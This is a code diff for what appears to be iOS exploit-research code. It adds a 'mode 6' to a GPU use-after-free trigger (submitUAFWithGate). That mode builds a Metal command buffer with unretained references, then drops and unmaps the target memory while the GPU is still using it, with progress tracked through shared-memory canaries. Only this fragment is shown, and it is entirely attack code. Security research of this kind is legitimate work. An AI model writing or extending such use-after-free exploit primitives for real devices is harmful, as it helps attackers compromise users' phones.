@@ -77,7 +77,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     gpu_canary_store(c, 6, 1); /* helper_ready */
 
     uint32_t mode = gpu_canary_load(c, 9);
-    if (mode == 0 || mode == 1 || mode == 3 || mode == 4 || mode == 5) {
+    if (mode == 0 || mode == 1 || mode == 3 || mode == 4 || mode == 5 || mode == 6) {
         [self submitUAFWithGate:c dir:dir mode:mode];
     }
 
@@ -153,7 +153,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     } else {
         target = mmap(NULL, GPU_CANARY_BYTES, PROT_READ | PROT_WRITE,
                       MAP_PRIVATE | MAP_ANON, -1, 0);
-        if (mode == 4) {
+        if (mode == 4 || mode == 6) {
             gpu_canary_store(c, 2, 0xC0FFEE11u);
         }
     }
@@ -189,7 +189,9 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     if (!gateBuf || !targetBuf) { gpu_canary_store(c, 7, 0xC7); [self fail:0xC7]; }
 
     uint32_t limit = 1500000000u;
-    id<MTLCommandBuffer> cb = [queue commandBuffer];
+    id<MTLCommandBuffer> cb = (mode == 6)
+        ? [queue commandBufferWithUnretainedReferences]
+        : [queue commandBuffer];
     id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
     if (!cb || !enc) { gpu_canary_store(c, 7, 0xC8); [self fail:0xC8]; }
 
@@ -203,6 +205,13 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     [cb commit];
 
     gpu_canary_store(c, 5, 1);
+
+    if (mode == 6) {
+        /* Unretained command buffer: drop the buffer object and unmap the
+         * target now, while the GPU is still using it. */
+        targetBuf = nil;
+        munmap(target, GPU_CANARY_BYTES);
+    }
 
     for (int i = 0; i < 100; i++) {
         if (gpu_canary_load(c, 0) != 0) break;
